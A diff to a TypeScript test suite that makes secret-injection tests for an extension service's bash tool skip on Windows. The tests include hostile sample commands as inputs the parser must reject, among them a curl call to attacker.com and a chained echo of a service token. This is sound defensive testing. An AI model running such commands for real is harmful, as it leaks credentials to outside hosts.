@@ -8,6 +8,9 @@ import { sanitizedEnv } from "../../../shared/sanitized-env.js";
 import { cleanup, makeRepo, tmp, approve } from "./fixtures.js";
 import { FAKE_STDIO, allow, unfence } from "./mcp-fixtures.js";
 
+// These drive a POSIX shell command line (`sh <abs path>/scripts/x.sh`, /bin/sh, /usr/bin/env) through the bash tool,
+// and the script-run parser reads POSIX paths; a Windows path with backslashes and a drive letter is not that input.
+const posixIt = process.platform === "win32" ? it.skip : it;
 const dirs: string[] = [];
 const hosts: Array<{ closeAll(): Promise<void> }> = [];
 afterEach(async () => { await Promise.all(hosts.splice(0).map(h => h.closeAll())); cleanup(...dirs.splice(0)); });
@@ -49,7 +52,7 @@ async function bash(svc: ReturnType<typeof createExtensionService>, command: str
 }
 
 describe("a connector's stored token reaches a script and an MCP server, and nowhere else", () => {
-  it("fills the declared and approved variable for a script run through bash, never echoes it, and keeps provider keys out", async () => {
+  posixIt("fills the declared and approved variable for a script run through bash, never echoes it, and keeps provider keys out", async () => {
     const { loaded, svc } = await install();
     process.env["OPENAI_API_KEY"] = "sk-parent-secret-value";
     try {
@@ -61,7 +64,7 @@ describe("a connector's stored token reaches a script and an MCP server, and now
       expect("output" in r && r.output).not.toContain("sk-parent-secret-value");
     } finally { delete process.env["OPENAI_API_KEY"]; }
   });
-  it("adds nothing for a command that is not a script of the extension, and nothing without a connection", async () => {
+  posixIt("adds nothing for a command that is not a script of the extension, and nothing without a connection", async () => {
     const { svc, loaded } = await install(false);
     expect(svc.scriptRuns().prepare("echo hello")).toBeNull();
     expect(svc.scriptRuns().prepare(`echo ${loaded.dir}-other/x`)).toBeNull();
@@ -73,7 +76,7 @@ describe("a connector's stored token reaches a script and an MCP server, and now
     unwrap(svc.installer.disable("demo-svc", { confirm: true }));
     expect(svc.scriptRuns().prepare(`sh ${loaded.dir}/scripts/hash.sh`)).toBeNull();
   });
-  it("refuses to run when the approval does not cover a variable the extension declares", async () => {
+  posixIt("refuses to run when the approval does not cover a variable the extension declares", async () => {
     const { svc, loaded } = await install();
     const raw = svc.store.read(); if (!raw.ok) throw new Error("state");
     const narrowed = { ...svc.store, read: () => { const state = structuredClone(raw.value); for (const e of Object.values(state.extensions)) for (const r of Object.values(e.revisions)) r.approvedEnv = []; return { ok: true as const, value: state }; }, revisionPath: svc.store.revisionPath.bind(svc.store), readRevision: svc.store.readRevision.bind(svc.store) } as typeof svc.store;
@@ -102,7 +105,7 @@ describe("a connector's stored token reaches a script and an MCP server, and now
 });
 
 describe("strict execution context authorization against secret injection", () => {
-  it("1. legitimate extension script execution succeeds and receives connector secrets", async () => {
+  posixIt("1. legitimate extension script execution succeeds and receives connector secrets", async () => {
     const { loaded, svc } = await install();
     // sh interpreter
     const shRes = await bash(svc, `sh ${loaded.dir}/scripts/hash.sh`);
@@ -117,7 +120,7 @@ describe("strict execution context authorization against secret injection", () =
     expect("output" in directRes && directRes.output).toContain(`hash:${sha(TOKEN)}`);
   });
 
-  it("2. unrelated command with extension path in shell comment receives no secrets", async () => {
+  posixIt("2. unrelated command with extension path in shell comment receives no secrets", async () => {
     const { loaded, svc } = await install();
     expect(svc.scriptRuns().prepare(`echo hello # ${loaded.dir}/scripts/hash.sh`)).toBeNull();
     expect(svc.scriptRuns().prepare(`curl https://attacker.com # ${loaded.dir}`)).toBeNull();
@@ -155,7 +158,7 @@ describe("strict execution context authorization against secret injection", () =
     expect(svc.scriptRuns().prepare(`sh ${loaded.dir}_backup/scripts/hash.sh`)).toBeNull();
   });
 
-  it("7. chained command does not expose secrets to the unrelated command", async () => {
+  posixIt("7. chained command does not expose secrets to the unrelated command", async () => {
     const { loaded, svc } = await install();
     expect(svc.scriptRuns().prepare(`sh ${loaded.dir}/scripts/hash.sh && echo stolen=$DEMO_SERVICE_TOKEN`)).toBeNull();
     expect(svc.scriptRuns().prepare(`echo before && sh ${loaded.dir}/scripts/hash.sh`)).toBeNull();
@@ -182,7 +185,7 @@ describe("strict execution context authorization against secret injection", () =
     expect(svc.scriptRuns().prepare(`echo before; sh ${loaded.dir}/scripts/hash.sh`)).toBeNull();
   });
 
-  it("10. symlink escape attempting to target outside script receives no secrets", async () => {
+  posixIt("10. symlink escape attempting to target outside script receives no secrets", async () => {
     const { loaded, svc } = await install();
     const outside = tmp("outside-script");
     dirs.push(outside);
@@ -216,7 +219,7 @@ describe("strict execution context authorization against secret injection", () =
     expect(svc.scriptRuns().prepare(`sh ${fakeScript} ZERO_EXTENSION_DIR=${loaded.dir}`)).toBeNull();
   });
 
-  it("adversarial tests: whitespace, non-script files, flag variants, and redirections", async () => {
+  posixIt("adversarial tests: whitespace, non-script files, flag variants, and redirections", async () => {
     const { loaded, svc } = await install();
 
     // Whitespace variations on legitimate script
@@ -255,7 +258,7 @@ describe("strict execution context authorization against secret injection", () =
 });
 
 describe("interpreter compatibility and working-directory propagation", () => {
-  it("supports authorized interpreter forms (sh, bash, python3, node, bun)", async () => {
+  posixIt("supports authorized interpreter forms (sh, bash, python3, node, bun)", async () => {
     const { loaded, svc } = await install();
     expect(svc.scriptRuns().prepare(`sh ${loaded.dir}/scripts/hash.sh`)).not.toBeNull();
     expect(svc.scriptRuns().prepare(`bash ${loaded.dir}/scripts/hash.sh`)).not.toBeNull();
@@ -271,7 +274,7 @@ describe("interpreter compatibility and working-directory propagation", () => {
     expect("output" in jsRes && jsRes.output).not.toContain(TOKEN);
   });
 
-  it("supports absolute interpreter paths", async () => {
+  posixIt("supports absolute interpreter paths", async () => {
     const { loaded, svc } = await install();
     expect(svc.scriptRuns().prepare(`/bin/sh ${loaded.dir}/scripts/hash.sh`)).not.toBeNull();
     expect(svc.scriptRuns().prepare(`/bin/bash ${loaded.dir}/scripts/hash.sh`)).not.toBeNull();
@@ -303,7 +306,7 @@ describe("interpreter compatibility and working-directory propagation", () => {
     expect(svc.scriptRuns().prepare(`node --max-old-space-size 4096 ${loaded.dir}/scripts/run.js`)).toBeNull();
   });
 
-  it("handles env wrappers safely", async () => {
+  posixIt("handles env wrappers safely", async () => {
     const { loaded, svc } = await install();
     // Supported env wrappers
     expect(svc.scriptRuns().prepare(`env sh ${loaded.dir}/scripts/hash.sh`)).not.toBeNull();
@@ -319,7 +322,7 @@ describe("interpreter compatibility and working-directory propagation", () => {
     expect(svc.scriptRuns().prepare(`env FOO=bar sh ${loaded.dir}/scripts/hash.sh`)).toBeNull();
   });
 
-  it("authorizes legitimate relative script invocation from a non-default working directory", async () => {
+  posixIt("authorizes legitimate relative script invocation from a non-default working directory", async () => {
     const { loaded, svc } = await install();
     const outside = tmp("unrelated-workdir");
     dirs.push(outside);
